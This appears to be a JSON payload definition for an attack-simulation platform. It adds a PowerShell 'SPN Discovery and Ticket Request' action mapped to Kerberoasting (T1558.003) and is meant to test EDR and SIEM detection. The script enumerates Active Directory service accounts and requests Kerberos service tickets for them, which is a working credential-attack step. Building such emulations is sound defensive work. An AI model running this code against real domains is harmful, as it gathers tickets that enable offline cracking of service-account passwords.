@@ -1,0 +1,69 @@
+{
+  "command_content": "$ErrorActionPreference='SilentlyContinue'\n$nc=''\ntry { $root=[ADSI]''; $nc=[string]$root.distinguishedName } catch { $nc='' }\nif ([string]::IsNullOrWhiteSpace($nc)) { Write-Output 'KERBEROAST_STATUS=NOT_DOMAIN_JOINED'; exit 0 }\n$domain=(($nc -split ',') | Where-Object { $_.Trim().StartsWith('DC=') } | ForEach-Object { $_.Trim().Substring(3) }) -join '.'\nif ([string]::IsNullOrWhiteSpace($domain)) { $domain=$env:USERDNSDOMAIN }\n$targets=New-Object System.Collections.ArrayList\ntry {\n  Add-Type -AssemblyName System.IdentityModel\n  $searcher=New-Object System.DirectoryServices.DirectorySearcher\n  $searcher.SearchRoot=New-Object System.DirectoryServices.DirectoryEntry(('LDAP://' + $nc))\n  $searcher.Filter='(&(objectClass=user)(servicePrincipalName=*))'\n  $searcher.PageSize=50\n  $null=$searcher.PropertiesToLoad.Add('samaccountname')\n  $null=$searcher.PropertiesToLoad.Add('serviceprincipalname')\n  foreach($r in @($searcher.FindAll())){\n    $sam=[string]$r.Properties['samaccountname'][0]\n    foreach($spn in $r.Properties['serviceprincipalname']){\n      if($targets.Count -lt 10 -and $spn){ $null=$targets.Add((New-Object psobject -Property @{ Spn=[string]$spn; Account=$sam })) }\n    }\n  }\n} catch { Write-Output 'KERBEROAST_STATUS=query_error'; exit 0 }\nWrite-Output \"KERBEROAST_STATUS=running domain=$domain spn_candidates=$($targets.Count)\"\n$requested=0\nforeach($t in $targets){\n  try {\n    $null=New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $t.Spn\n    Write-Output \"KERBEROAST_SPN=$($t.Spn):ticket requested\"\n    if($t.Account){ Write-Output \"KERBEROAST_ACCOUNT=$($t.Account)\" }\n    $requested++\n  } catch { Write-Output \"KERBEROAST_SPN=$($t.Spn):error\" }\n}\nWrite-Output \"KERBEROAST_STATUS=done requested=$requested total=$($targets.Count)\"\nexit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1558.003"
+  ],
+  "payload_cleanup_command": "klist purge | Out-Null\nWrite-Output 'CLEANUP_STATUS=ticket cache purged'\nexit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Emulates the discovery and ticket-request half of Kerberoasting on a domain-joined Windows host with built-in components only. A System.DirectoryServices.DirectorySearcher query (&(objectClass=user)(servicePrincipalName=*)) over the domain naming context lists accounts that carry a servicePrincipalName, capped at the first ten SPNs. For each one the action instantiates System.IdentityModel.Tokens.KerberosRequestorSecurityToken, which makes the host request a Kerberos service ticket (TGS) for that SPN, and prints KERBEROAST_SPN=<spn>:ticket requested or KERBEROAST_SPN=<spn>:error, plus KERBEROAST_ACCOUNT=<sAMAccountName> and a KERBEROAST_STATUS total. Each requested ticket is added to the host's local Kerberos ticket cache; the cleanup command runs klist purge to remove the cached tickets. On a host that is not domain-joined the action prints KERBEROAST_STATUS=NOT_DOMAIN_JOINED and ends with exit code 0.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "ISPM",
+      "SIEM",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "937afa46-394c-5f0f-9262-769c0fab89b5",
+  "payload_name": "SPN Discovery and Ticket Request",
+  "payload_output_parsers": [
+    {
+      "output_parser_contract_output_elements": [
+        {
+          "contract_output_element_is_finding": true,
+          "contract_output_element_key": "username",
+          "contract_output_element_name": "Username",
+          "contract_output_element_regex_groups": [
+            {
+              "regex_group_field": "username",
+              "regex_group_index_values": "$1$"
+            }
+          ],
+          "contract_output_element_rule": "KERBEROAST_ACCOUNT=([^\r\n]+)",
+          "contract_output_element_type": "username"
+        },
+        {
+          "contract_output_element_is_finding": true,
+          "contract_output_element_key": "computer_2",
+          "contract_output_element_name": "Computer",
+          "contract_output_element_regex_groups": [
+            {
+              "regex_group_field": "computer",
+              "regex_group_index_values": "$1$"
+            }
+          ],
+          "contract_output_element_rule": "KERBEROAST_SPN=[^/\r\n]+/([^:/\r\n]+):ticket requested",
+          "contract_output_element_type": "computer"
+        }
+      ],
+      "output_parser_mode": "STDOUT",
+      "output_parser_type": "REGEX"
+    }
+  ],
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
